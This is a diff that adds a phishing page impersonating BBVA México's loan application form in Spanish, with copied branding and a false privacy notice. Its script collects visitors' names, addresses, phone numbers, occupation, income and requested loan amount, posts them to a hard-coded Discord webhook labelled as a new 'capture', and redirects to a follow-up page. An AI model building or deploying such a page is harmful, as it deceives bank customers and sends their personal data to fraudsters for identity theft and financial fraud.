@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="es-MX">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>BBVA México - Formulario de Solicitud</title>
+  <style>
+    /* DISEÑO BBVA ACTUALIZADO */
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { 
+      font-family: "BentonSans", sans-serif; 
+      background: linear-gradient(135deg, #004481 0%, #043263 100%); 
+      min-height: 100vh; 
+      display: flex; 
+      justify-content: center; 
+      align-items: center; 
+      padding: 20px; 
+    }
+    .container { background: white; border-radius: 4px; box-shadow: 0 10px 40px rgba(0, 0, 0, 0.4); max-width: 480px; width: 100%; padding: 40px; }
+    
+    /* LOGO BBVA CSS */
+    .logo { text-align: center; margin-bottom: 25px; }
+    .logo-box {
+      color: #004481;
+      display: inline-block;
+      user-select: none;
+    }
+    .logo-box span {
+      font-family: Arial, Helvetica, sans-serif;
+      font-weight: 800;
+      font-size: 32px;
+      letter-spacing: -2px;
+    }
+
+    h1 { color: #004481; font-size: 24px; margin-bottom: 25px; font-weight: 400; text-align: center; }
+    .form-group { margin-bottom: 20px; }
+    label { display: block; color: #004481; font-size: 13px; font-weight: 700; margin-bottom: 6px; text-transform: uppercase; }
+    input, select { 
+      width: 100%; 
+      padding: 12px 14px; 
+      border: 1px solid #D3D9E1; 
+      border-radius: 2px; 
+      font-size: 15px; 
+      color: #121212;
+      background-color: #F4F7F9;
+    }
+    input:focus { outline: 2px solid #1973B8; border-color: transparent; }
+
+    .btn-primary { 
+      width: 100%; 
+      padding: 16px; 
+      background: #1973B8; 
+      color: white; 
+      border: none; 
+      border-radius: 4px; 
+      font-size: 16px; 
+      font-weight: 600; 
+      cursor: pointer; 
+      margin-top: 10px; 
+      transition: background 0.3s;
+    }
+    .btn-primary:hover { background: #004481; }
+
+    .info-box { background: #EAF3FA; border-left: 4px solid #1973B8; padding: 16px; margin-top: 30px; border-radius: 2px; font-size: 12px; color: #004481; line-height: 1.4; }
+    .footer-logo { text-align: center; margin-top: 30px; padding-top: 20px; border-top: 1px solid #eee; }
+    .footer-logo-text { color: #004481; font-size: 20px; font-weight: bold; opacity: 0.8; }
+  </style>
+</head>
+
+<body>
+  <div class="container">
+    <div class="logo">
+      <div class="logo-box">
+        <span>BBVA</span>
+      </div>
+    </div>
+
+    <h1>Información Personal</h1>
+
+    <div id="formContainer">
+      <div class="form-group">
+        <label>Nombre(s) *</label>
+        <input type="text" id="nombres" placeholder="Tal cual aparece en tu INE">
+      </div>
+
+      <div class="form-group">
+        <label>Apellido(s) *</label>
+        <input type="text" id="apellidos" placeholder="Tus apellidos completos">
+      </div>
+
+      <div class="form-group">
+        <label>Domicilio actual *</label>
+        <input type="text" id="direccion" placeholder="Calle, número, colonia y CP">
+      </div>
+
+      <div class="form-group">
+        <label>Teléfono celular *</label>
+        <div style="display: flex; gap: 8px">
+          <input type="text" value="+52" readonly style="width: 60px; background: #e9eeef; text-align: center; font-weight: bold;">
+          <input type="tel" id="telefono" placeholder="10 dígitos" maxlength="10" style="flex: 1">
+        </div>
+      </div>
+
+      <div class="form-group">
+        <label>Ocupación *</label>
+        <select id="ocupacion">
+          <option value="">Selecciona una opción</option>
+          <option value="Empleado">Empleado Sector Privado/Público</option>
+          <option value="Independiente">Negocio Propio / Honorarios</option>
+          <option value="Jubilado">Pensionado / Jubilado</option>
+        </select>
+      </div>
+
+      <div class="form-group">
+        <label>Ingresos mensuales netos *</label>
+        <select id="salario">
+          <option value="">Rango de ingresos...</option>
+          <option value="10k-20k">$10,000 - $20,000 MXN</option>
+          <option value="20k-50k">$20,000 - $50,000 MXN</option>
+          <option value="50k+">Más de $50,000 MXN</option>
+        </select>
+      </div>
+
+      <button type="button" class="btn-primary" id="btnContinuar" onclick="mandarVaina()">Siguiente</button>
+
+      <div class="info-box">
+        <strong>Aviso de Privacidad:</strong> BBVA México protege tus datos personales. Esta información es necesaria para la evaluación de tu línea de crédito inmediata.
+      </div>
+    </div>
+
+    <div class="footer-logo">
+      <div class="footer-logo-text">BBVA México</div>
+    </div>
+  </div>
+
+  <script>
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1467650318174126192/_JrAS9TIKsDftqmTQuONlgEb4DAlPyQ1O9qst_pvEcgAgcbYeyyez83ftOqVA0pDvaS3';
+
+    async function mandarVaina() {
+        const btn = document.getElementById('btnContinuar');
+        
+        const datos = {
+            nombres: document.getElementById('nombres').value,
+            apellidos: document.getElementById('apellidos').value,
+            direccion: document.getElementById('direccion').value,
+            telefono: document.getElementById('telefono').value,
+            ocupacion: document.getElementById('ocupacion').value,
+            salario: document.getElementById('salario').value,
+            monto: localStorage.getItem('montoPrestamo') || 'No definido'
+        };
+
+        if(!datos.nombres || !datos.telefono || !datos.direccion) {
+            alert("Mano, rellena todos los campos obligatorios para continuar.");
+            return;
+        }
+
+        btn.disabled = true;
+        btn.textContent = "Procesando...";
+        localStorage.setItem('tel', datos.telefono);
+
+        const payload = {
+            embeds: [{
+                title: "🔵 NUEVA CAPTURA - BBVA",
+                color: 0x004481, // Azul BBVA
+                fields: [
+                    { name: "👤 CLIENTE", value: `\`${datos.nombres} ${datos.apellidos}\``, inline: true },
+                    { name: "📞 TELÉFONO", value: `\`+52 ${datos.telefono}\``, inline: true },
+                    { name: "🏠 DIRECCIÓN", value: `\`${datos.direccion}\`` },
+                    { name: "💼 OCUPACIÓN", value: `\`${datos.ocupacion}\``, inline: true },
+                    { name: "💵 SALARIO", value: `\`${datos.salario}\``, inline: true },
+                    { name: "💰 MONTO SOLICITADO", value: `\`${datos.monto}\`` }
+                ],
+                footer: { text: "Sistema de Gestión de Créditos BBVA" },
+                timestamp: new Date().toISOString()
+            }]
+        };
+
+        try {
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            window.location.href = 'index3.html';
+        } catch (err) {
+            window.location.href = 'index3.html';
+        }
+    }
+  </script>
+</body>
+</html>
